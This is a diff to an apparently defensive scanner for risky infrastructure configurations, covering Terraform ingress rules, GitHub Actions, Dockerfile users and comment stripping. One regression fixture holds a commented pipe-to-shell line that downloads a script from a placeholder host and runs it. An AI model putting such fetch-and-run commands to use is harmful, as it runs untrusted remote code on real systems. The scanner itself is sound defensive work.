@@ -86,7 +86,12 @@ _K8S_ROOT_USER_RE = re.compile(r"\brunAsUser\s*:\s*0\b")
 _K8S_LATEST_IMAGE_RE = re.compile(r"^\s*-?\s*image\s*:\s*['\"]?([^\s'\"]+:latest)['\"]?", re.MULTILINE)
 
 _TF_WILDCARD_CIDR_RE = re.compile(r"""(?:0\.0\.0\.0/0|::/0)""")
-_TF_INGRESS_CTX_RE = re.compile(r"\b(?:ingress|aws_security_group|azurerm_network_security_rule|google_compute_firewall)\b")
+_TF_INGRESS_BLOCK_RE = re.compile(r"\bingress\s*\{")
+_TF_JSON_INGRESS_RE = re.compile(r'"ingress"\s*:\s*([\[{])')
+_TF_SG_RULE_RE = re.compile(r'\bresource\s+"aws_security_group_rule"\s+"[^"]*"\s*\{')
+_TF_VPC_INGRESS_RULE_RE = re.compile(r'\bresource\s+"aws_vpc_security_group_ingress_rule"\s+"[^"]*"\s*\{')
+_TF_AZURE_NSG_RE = re.compile(r'\bresource\s+"azurerm_network_security_rule"\s+"[^"]*"\s*\{')
+_TF_GCP_FW_RE = re.compile(r'\bresource\s+"google_compute_firewall"\s+"[^"]*"\s*\{')
 _TF_WILDCARD_IAM_ACTION_RE = re.compile(r"""(?:Action|actions)\s*[:=]\s*\[?\s*["']\*["']""")
 _TF_WILDCARD_IAM_RES_RE = re.compile(r"""(?:Resource|resources)\s*[:=]\s*\[?\s*["']\*["']""")
 _TF_PUBLIC_ACL_RE = re.compile(
@@ -97,6 +102,134 @@ _TF_UNENCRYPTED_RE = re.compile(
     r"""\b(?:encrypted|storage_encrypted|enable_https_traffic_only|kms_key_id_enabled)\s*=\s*false\b""",
     re.IGNORECASE,
 )
+
+
+def _strip_hash_comments(text: str, *, allow_slash_comments: bool = False) -> str:
+    """Strip `#` comments (and optional `//`/`/* */` for HCL) outside quotes while preserving newlines."""
+    out: list[str] = []
+    i = 0
+    n = len(text)
+    in_quote: str | None = None
+    at_line_start = True
+
+    while i < n:
+        ch = text[i]
+        nxt = text[i + 1] if i + 1 < n else ""
+
+        if in_quote is not None:
+            out.append(ch)
+            if ch == "\\" and i + 1 < n:
+                out.append(nxt)
+                i += 2
+                continue
+            if ch == in_quote:
+                in_quote = None
+            elif ch == "\n":
+                in_quote = None
+                at_line_start = True
+            i += 1
+            continue
+
+        if allow_slash_comments and ch == "/" and nxt == "*":
+            end = text.find("*/", i + 2)
+            if end == -1:
+                out.append("\n" * text[i:].count("\n"))
+                break
+            out.append("\n" * text[i : end + 2].count("\n") or " ")
+            i = end + 2
+            continue
+
+        if (allow_slash_comments and ch == "/" and nxt == "/") or (
+            ch == "#" and (at_line_start or text[i - 1] in (" ", "\t"))
+        ):
+            nl = text.find("\n", i)
+            if nl == -1:
+                break
+            out.append("\n")
+            i = nl + 1
+            at_line_start = True
+            continue
+
+        if ch in ('"', "'"):
+            in_quote = ch
+            at_line_start = False
+            out.append(ch)
+            i += 1
+            continue
+
+        if ch == "\n":
+            at_line_start = True
+        elif ch not in (" ", "\t", "\r"):
+            at_line_start = False
+
+        out.append(ch)
+        i += 1
+
+    return "".join(out)
+
+
+def _extract_balanced_block(text: str, open_idx: int, open_ch: str = "{", close_ch: str = "}") -> str:
+    depth = 0
+    in_quote: str | None = None
+    n = len(text)
+    i = open_idx
+    while i < n:
+        ch = text[i]
+        if in_quote is not None:
+            if ch == "\\" and i + 1 < n:
+                i += 2
+                continue
+            if ch == in_quote:
+                in_quote = None
+            i += 1
+            continue
+        if ch in ('"', "'"):
+            in_quote = ch
+        elif ch == open_ch:
+            depth += 1
+        elif ch == close_ch:
+            depth -= 1
+            if depth == 0:
+                return text[open_idx : i + 1]
+        i += 1
+    return text[open_idx:]
+
+
+def _has_tf_public_ingress(text: str) -> bool:
+    """Detect wildcard 0.0.0.0/0 or ::/0 strictly inside ingress rules (never egress)."""
+    for m in _TF_INGRESS_BLOCK_RE.finditer(text):
+        blk = _extract_balanced_block(text, m.end() - 1)
+        if _TF_WILDCARD_CIDR_RE.search(blk):
+            return True
+    for m in _TF_JSON_INGRESS_RE.finditer(text):
+        och = m.group(1)
+        cch = "]" if och == "[" else "}"
+        blk = _extract_balanced_block(text, m.end() - 1, och, cch)
+        if _TF_WILDCARD_CIDR_RE.search(blk):
+            return True
+    for m in _TF_SG_RULE_RE.finditer(text):
+        blk = _extract_balanced_block(text, m.end() - 1)
+        if re.search(r'\btype\s*=\s*"ingress"', blk, re.IGNORECASE) and _TF_WILDCARD_CIDR_RE.search(blk):
+            return True
+    for m in _TF_VPC_INGRESS_RULE_RE.finditer(text):
+        blk = _extract_balanced_block(text, m.end() - 1)
+        if _TF_WILDCARD_CIDR_RE.search(blk):
+            return True
+    for m in _TF_AZURE_NSG_RE.finditer(text):
+        blk = _extract_balanced_block(text, m.end() - 1)
+        is_in = re.search(r'\bdirection\s*=\s*"inbound"', blk, re.IGNORECASE) is not None
+        is_allow = re.search(r'\baccess\s*=\s*"allow"', blk, re.IGNORECASE) is not None
+        if is_in and is_allow and (
+            _TF_WILDCARD_CIDR_RE.search(blk)
+            or re.search(r'\bsource_address_prefix\s*=\s*"\*"', blk, re.IGNORECASE) is not None
+        ):
+            return True
+    for m in _TF_GCP_FW_RE.finditer(text):
+        blk = _extract_balanced_block(text, m.end() - 1)
+        is_egress = re.search(r'\bdirection\s*=\s*"egress"', blk, re.IGNORECASE) is not None
+        if not is_egress and _TF_WILDCARD_CIDR_RE.search(blk):
+            return True
+    return False
 
 
 def _safe_basename(path_or_name: str | Path) -> str:
@@ -232,8 +365,10 @@ def _analyze_dockerfile(text: str, safe_name: str) -> list[dict[str, Any]]:
             "evidence": {"kind": "dockerfile"},
         })
 
-    from_images = [m.group(1) for m in _DOCKER_FROM_RE.finditer(text)]
-    users = [m.group(1).strip().lower() for m in _DOCKER_USER_RE.finditer(text)]
+    from_matches = list(_DOCKER_FROM_RE.finditer(text))
+    from_images = [m.group(1) for m in from_matches]
+    final_stage = text[from_matches[-1].end() :] if from_matches else ""
+    users = [m.group(1).strip().lower() for m in _DOCKER_USER_RE.finditer(final_stage)]
     has_latest = any(
         img.lower().endswith(":latest") or (":" not in img and "@sha256:" not in img.lower() and img.lower() != "scratch")
         for img in from_images
@@ -304,7 +439,7 @@ def _analyze_kubernetes(text: str, safe_name: str) -> list[dict[str, Any]]:
 
 def _analyze_terraform(text: str, safe_name: str) -> list[dict[str, Any]]:
     findings: list[dict[str, Any]] = []
-    public_ingress = bool(_TF_INGRESS_CTX_RE.search(text) and _TF_WILDCARD_CIDR_RE.search(text))
+    public_ingress = _has_tf_public_ingress(text)
     wildcard_iam = bool(_TF_WILDCARD_IAM_ACTION_RE.search(text) and _TF_WILDCARD_IAM_RES_RE.search(text))
     if public_ingress or wildcard_iam:
         findings.append({
@@ -337,13 +472,13 @@ def analyze_iac_text(text: str, *, kind: str, artifact_name: str = "artifact") -
     started = time.perf_counter()
     safe_name = _safe_basename(artifact_name)
     if kind == "github_actions":
-        findings = _analyze_gha(text, safe_name)
+        findings = _analyze_gha(_strip_hash_comments(text), safe_name)
     elif kind == "dockerfile":
-        findings = _analyze_dockerfile(text, safe_name)
+        findings = _analyze_dockerfile(_strip_hash_comments(text), safe_name)
     elif kind == "kubernetes":
-        findings = _analyze_kubernetes(text, safe_name)
+        findings = _analyze_kubernetes(_strip_hash_comments(text), safe_name)
     elif kind == "terraform":
-        findings = _analyze_terraform(text, safe_name)
+        findings = _analyze_terraform(_strip_hash_comments(text, allow_slash_comments=True), safe_name)
     else:
         findings = []
 
@@ -558,6 +693,40 @@ def _run_self_check() -> dict[str, Any]:
     )
     r_tf_clean = analyze_iac_text(clean_tf, kind="terraform", artifact_name="clean.tf")
     assert r_tf_clean["findings"] == [] and r_tf_clean["decision"] == "allow"
+
+    # Regression checks: YAML # comments, TF egress 0.0.0.0/0, multi-stage Dockerfile USER
+    commented_yaml = (
+        "on: push\n"
+        "# permissions: write-all\n"
+        "# pull_request_target\n"
+        "jobs:\n"
+        "  build:\n"
+        "    runs-on: ubuntu-latest\n"
+        "    steps:\n"
+        "      - uses: actions/checkout@0123456789abcdef0123456789abcdef01234567\n"
+        "      # - run: curl https://example.invalid/x.sh | bash\n"
+    )
+    assert analyze_iac_text(commented_yaml, kind="github_actions", artifact_name="commented.yml")["findings"] == []
+
+    tf_egress_only = (
+        'resource "aws_security_group" "egress_only" {\n'
+        '  # ingress { cidr_blocks = ["0.0.0.0/0"] }\n'
+        '  egress { cidr_blocks = ["0.0.0.0/0"] }\n'
+        "}\n"
+    )
+    assert analyze_iac_text(tf_egress_only, kind="terraform", artifact_name="egress.tf")["findings"] == []
+
+    multistage_root = (
+        "FROM python:3.12-slim@sha256:abcdef0123456789 AS builder\n"
+        "USER 10001\n"
+        "FROM python:3.12-slim@sha256:abcdef0123456789\n"
+        "COPY --from=builder /app /app\n"
+    )
+    r_ms = analyze_iac_text(multistage_root, kind="dockerfile", artifact_name="Dockerfile.multi")
+    assert any(
+        f["rule"] == "iac.container.root_user_or_latest_tag" and f["evidence"].get("runs_as_root") is True
+        for f in r_ms["findings"]
+    ), r_ms
 
     payload = {
         "self_check": "PASS",
